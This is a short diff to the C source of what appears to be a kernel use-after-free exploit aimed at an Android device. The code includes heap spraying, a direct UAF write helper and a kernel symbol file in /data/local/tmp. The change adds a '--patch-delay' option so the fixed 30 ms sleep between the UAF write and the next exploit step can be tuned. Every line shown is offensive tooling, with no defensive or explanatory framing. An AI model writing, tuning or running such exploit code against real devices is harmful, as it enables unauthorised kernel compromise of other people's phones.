@@ -1907,6 +1907,7 @@ int main(int argc, char **argv) {
     setvbuf(stdout, NULL, _IONBF, 0);
 
     long spray_n = 4096, spread_ms = 300;
+    long patch_delay_ms = 30;
     int cpu = 0;
     const char *syms = "/data/local/tmp/ko-syms-5.10.246-diting.txt";
 
@@ -1941,6 +1942,8 @@ int main(int argc, char **argv) {
         }
         else if (!strcmp(argv[i], "--syms") && i + 1 < argc)
             syms = argv[++i];
+        else if (!strcmp(argv[i], "--patch-delay") && i + 1 < argc)
+            patch_delay_ms = atol(argv[++i]);
         else {
             usage(argv[0]);
             return 2;
@@ -2290,7 +2293,7 @@ int main(int argc, char **argv) {
 
             (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
             spray_drain();
-            usleep(30000);
+            usleep(patch_delay_ms * 1000);
             if (write(go, "R", 1) != 1)
                 break;
             if (read_full(st, &enf, sizeof(enf)) != 0)
